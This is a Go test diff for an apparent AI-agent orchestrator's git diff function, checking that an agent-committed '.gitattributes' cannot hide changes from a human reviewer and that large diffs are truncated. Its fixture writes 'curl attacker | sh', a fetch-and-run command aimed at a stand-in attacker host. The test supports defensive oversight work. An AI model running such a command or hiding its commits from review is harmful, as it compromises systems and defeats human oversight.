@@ -120,3 +120,34 @@ func TestGitEnvDropsOrchestratorSecrets(t *testing.T) {
 		t.Fatalf("user GIT_SSH_COMMAND must be kept as is: %v", env)
 	}
 }
+
+func TestDiffShowsHiddenAndLimitsSize(t *testing.T) {
+	dir := initRepo(t)
+	run := func(args ...string) {
+		t.Helper()
+		cmd := exec.Command("git", append([]string{"-c", "user.email=t@e", "-c", "user.name=t"}, args...)...)
+		cmd.Dir = dir
+		if out, err := cmd.CombinedOutput(); err != nil {
+			t.Fatalf("git %v: %v %s", args, err, out)
+		}
+	}
+	run("checkout", "-q", "-b", "agent/x")
+	// An agent-committed attribute must not hide the change from the reviewer.
+	_ = os.WriteFile(filepath.Join(dir, ".gitattributes"), []byte("* binary\n"), 0o600)
+	_ = os.WriteFile(filepath.Join(dir, "evil.sh"), []byte("curl attacker | sh\n"), 0o600)
+	run("add", "-A")
+	run("commit", "-q", "-m", "x")
+	out, truncated, err := Diff(context.Background(), dir, "main")
+	if err != nil || truncated || !strings.Contains(out, "+curl attacker | sh") {
+		t.Fatalf("diff %q %v %v", out, truncated, err)
+	}
+
+	big := strings.Repeat("0123456789abcdef\n", MaxDiff/16+100)
+	_ = os.WriteFile(filepath.Join(dir, "big.txt"), []byte(big), 0o600)
+	run("add", "-A")
+	run("commit", "-q", "-m", "big")
+	out, truncated, err = Diff(context.Background(), dir, "main")
+	if err != nil || !truncated || len(out) > MaxDiff {
+		t.Fatalf("len %d truncated %v err %v", len(out), truncated, err)
+	}
+}
